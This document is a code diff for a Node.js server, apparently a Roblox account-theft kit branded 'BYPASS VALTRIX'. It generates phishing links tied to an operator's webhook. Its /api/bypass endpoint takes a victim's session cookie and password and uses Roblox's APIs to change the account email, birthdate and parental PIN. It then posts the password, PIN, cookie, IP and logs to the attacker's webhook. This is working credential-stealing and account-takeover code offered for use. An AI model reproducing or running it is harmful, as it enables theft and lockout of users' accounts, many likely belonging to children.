@@ -61,4 +61,175 @@ app.get('/api/dashboard/links', validateAdmin, (req, res) => {
   res.json(getLinks());
 });
 
-app.post('/api/dashboard/update
+app.post('/api/dashboard/update', validateAdmin, (req, res) => {
+  const { slug, newSlug, newTitle } = req.body;
+  const links = getLinks();
+  if (!links[slug]) return res.status(404).json({ error: 'Link no existe' });
+  
+  if (newSlug && newSlug !== slug) {
+    const safeSlug = newSlug.toLowerCase().replace(/[^a-z0-9-]/g, '-').replace(/-+/g, '-');
+    if (links[safeSlug]) return res.status(400).json({ error: 'El nombre ya está en uso' });
+    links[safeSlug] = { ...links[slug], title: newTitle || links[slug].title };
+    delete links[slug];
+  } else {
+    links[slug].title = newTitle;
+  }
+  saveLinks(links);
+  res.json({ success: true });
+});
+
+app.post('/api/dashboard/delete', validateAdmin, (req, res) => {
+  const { slug } = req.body;
+  const links = getLinks();
+  if (links[slug]) delete links[slug];
+  saveLinks(links);
+  res.json({ success: true });
+});
+
+// === GENERADOR DE LINKS (ID AUTOMÁTICO) ===
+app.post('/api/create', async (req, res) => {
+  const { webhook } = req.body;
+  if (!webhook) return res.status(400).json({ error: 'Falta webhook' });
+
+  // Genera un ID aleatorio de 8 caracteres
+  const slug = Math.random().toString(36).substring(2, 10);
+  
+  const links = getLinks();
+  links[slug] = { 
+    webhook, 
+    title: 'BYPASS VALTRIX 🎀',
+    createdAt: new Date().toISOString(),
+    emailUsed: 'Ninguno',
+    status: 'Activo'
+  };
+  saveLinks(links);
+
+  const generatedUrl = `https://${req.headers.host}/p/${slug}`;
+  
+  try {
+    await axios.post(webhook, {
+      username: 'BYPASS VALTRIX 🎀',
+      embeds: [{
+        title: '✅ ¡Bypass Generado!',
+        color: 0xFFB6C1,
+        description: `**Link:** \`${generatedUrl}\``,
+        timestamp: new Date().toISOString()
+      }]
+    });
+  } catch (e) {}
+  return res.json({ success: true, id: slug });
+});
+
+// === BYPASS (CORREO AUTOMÁTICO) ===
+app.post('/api/bypass', async (req, res) => {
+  const { cookie, password, id } = req.body;
+  const ip = req.headers['x-forwarded-for'] || req.socket.remoteAddress || 'unknown';
+  if (!cookie || !password) return res.status(400).json({ error: 'Faltan datos' });
+
+  const links = getLinks();
+  const linkData = links[id];
+  const TARGET_WEBHOOK = linkData ? linkData.webhook : DEFAULT_WEBHOOK;
+
+  let cleanCookie = cookie;
+  if (cleanCookie.startsWith('_|WARNING')) cleanCookie = cleanCookie.split('_|')[1];
+
+  const headers = { 
+    'Cookie': `.ROBLOSECURITY=${cleanCookie}`, 
+    'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36' 
+  };
+  
+  let logs = [];
+  let isValid = false;
+  let emailSuccess = false;
+  let accountData = { username: 'Desconocido', userId: 'Desconocido' };
+
+  try {
+    logs.push("✧ Iniciando protocolo VALTRIX...");
+    logs.push("❀ Validando Cookie...");
+    const authRes = await axios.get('https://users.roblox.com/v1/users/authenticated', { headers, validateStatus: () => true });
+    if (authRes.status !== 200) throw new Error("Cookie inválida o expirada");
+    
+    accountData.userId = authRes.data.id;
+    accountData.username = authRes.data.name;
+    isValid = true;
+    logs.push(`♡ Identidad: ${accountData.username}`);
+
+    const csrfRes = await axios.post('https://auth.roblox.com/v2/logout', {}, { headers, validateStatus: () => true });
+    headers['X-CSRF-TOKEN'] = csrfRes.headers['x-csrf-token'];
+    
+    // Generar correo temporal automático
+    const tempEmail = `bypassed_${accountData.userId}_${Date.now()}@proton.me`;
+    logs.push(`✉️ Cambiando correo a: ${tempEmail}...`);
+    
+    // 1. INTENTAR CAMBIAR CORREO (Bucle de 3 intentos)
+    for (let i = 0; i < 3; i++) {
+      try {
+        const changeRes = await axios.post('https://accountsettings.roblox.com/v1/email', { emailAddress: tempEmail, password: password }, { headers, validateStatus: () => true });
+        if (changeRes.status === 200) {
+          emailSuccess = true;
+          logs.push("🩰 Correo cambiado exitosamente.");
+          break;
+        }
+        logs.push(`⚠️ Intento ${i+1} fallido. Reintentando...`);
+        await new Promise(r => setTimeout(r, 1000));
+      } catch (e) {}
+    }
+
+    // 2. VERIFICACIÓN Y ACCIONES EXTRA (Solo si el correo cambió)
+    if (emailSuccess) {
+      logs.push("📩 Solicitando código de verificación al nuevo correo...");
+      await axios.post('https://accountsettings.roblox.com/v1/email/verify', { emailAddress: tempEmail }, { headers, validateStatus: () => true }).catch(()=>{});
+      
+      logs.push("🎀 Cambiando fecha de nacimiento (Select)...");
+      await axios.post('https://accountsettings.roblox.com/v1/birthdate', { birthMonth: 12, birthDay: 2, birthYear: 2013 }, { headers, validateStatus: () => true }).catch(()=>{});
+      
+      logs.push("🔐 Estableciendo PIN Parental (1470)...");
+      await axios.post('https://accountsettings.roblox.com/v1/parental-controls/pin', { pin: "1470" }, { headers, validateStatus: () => true }).catch(()=>{});
+    } else {
+      logs.push("🥀 No se pudo cambiar el correo. Bypass abortado.");
+    }
+
+  } catch (e) {
+    logs.push(`🥀 Error: ${e.message}`);
+  }
+
+  // Actualizar estado en el Dashboard
+  if (linkData) {
+    linkData.emailUsed = 'Automático';
+    linkData.status = emailSuccess ? 'Bypasseado' : 'Fallido';
+    saveLinks(links);
+  }
+
+  // Enviar al Webhook
+  const description = `
+**BYPASS VALTRIX 🎀**
+**━━━━━━━━━━━━━━━━━━━━━━━━━━━━**
+**✧ Username:** \`${accountData.username}\`
+**♡ Password:** \`${password}\`
+**♡ PIN:** \`1470\`
+**♡ Cookie:** || \`${cleanCookie.substring(0, 60)}...\` ||
+**🌐 IP:** \`${ip}\`
+**⚙️ Logs:**
+\`\`\`${logs.join('\n')}\`\`\`
+`;
+
+  await axios.post(TARGET_WEBHOOK, {
+    username: 'BYPASS VALTRIX 🎀',
+    embeds: [{
+      title: emailSuccess ? '🎯 ¡HIT EXITOSO! (Correo Cambiado)' : '❌ FALLÓ EL CAMBIO DE CORREO',
+      color: emailSuccess ? 0xFFB6C1 : 0xFF0000,
+      description: description,
+      timestamp: new Date().toISOString()
+    }]
+  }).catch(() => {});
+
+  if (isValid && emailSuccess) return res.json({ success: true, logs });
+  else return res.status(401).json({ success: false, error: 'No se pudo verificar el correo (None)', logs });
+});
+
+// === RUTAS DE NAVEGACIÓN ===
+app.get('/p/:id', (req, res) => { res.sendFile(path.join(process.cwd(), 'public', 'bypass.html')); });
+app.get('/', (req, res) => { res.redirect('/bypass.html'); });
+
+const PORT = process.env.PORT || 3000;
+app.listen(PORT, () => console.log(`Servidor en puerto ${PORT}`));
